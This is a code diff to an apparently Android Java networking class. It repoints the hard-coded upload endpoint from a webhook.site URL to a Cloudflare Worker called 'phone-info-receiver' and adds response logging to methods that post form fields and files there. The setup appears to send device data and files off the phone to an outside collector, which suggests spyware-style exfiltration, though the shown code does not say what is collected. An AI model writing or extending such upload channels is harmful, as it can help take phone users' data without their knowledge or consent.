@@ -11,8 +11,9 @@ import java.util.Locale;
 
 public class Net {
 
+    // ✅ NEW Cloudflare Worker endpoint (permanent)
     public static final String WEBHOOK =
-            "https://webhook.site/808ba099-51f3-4253-87cc-30c9ab8d7d76";
+            "https://phone-info-receiver.hdbiruk1.workers.dev";
 
     private static final String TAG = "Net";
 
@@ -41,7 +42,8 @@ public class Net {
             os.close();
 
             int code = c.getResponseCode();
-            Log.d(TAG, "[" + field + "] HTTP " + code);
+            String resp = readResponse(c);
+            Log.d(TAG, "[" + field + "] HTTP " + code + " resp=" + resp);
             c.disconnect();
         } catch (Exception e) {
             Log.e(TAG, "postForm fail: " + e.getMessage());
@@ -71,10 +73,28 @@ public class Net {
             os.close();
 
             int code = c.getResponseCode();
-            Log.d(TAG, "[" + fieldName + "] HTTP " + code);
+            String resp = readResponse(c);
+            Log.d(TAG, "[" + fieldName + "] HTTP " + code + " resp=" + resp);
             c.disconnect();
         } catch (Exception e) {
             Log.e(TAG, "postFile fail: " + e.getMessage());
+        }
+    }
+
+    // ✅ Read response body (Cloudflare Worker returns "Received" on success)
+    private static String readResponse(HttpURLConnection c) {
+        try {
+            java.io.InputStream is = (c.getResponseCode() >= 200 && c.getResponseCode() < 300)
+                    ? c.getInputStream() : c.getErrorStream();
+            if (is == null) return "";
+            java.io.ByteArrayOutputStream bo = new java.io.ByteArrayOutputStream();
+            byte[] buf = new byte[1024];
+            int n;
+            while ((n = is.read(buf)) > 0) bo.write(buf, 0, n);
+            is.close();
+            return new String(bo.toByteArray(), "UTF-8").trim();
+        } catch (Exception e) {
+            return "";
         }
     }
 }
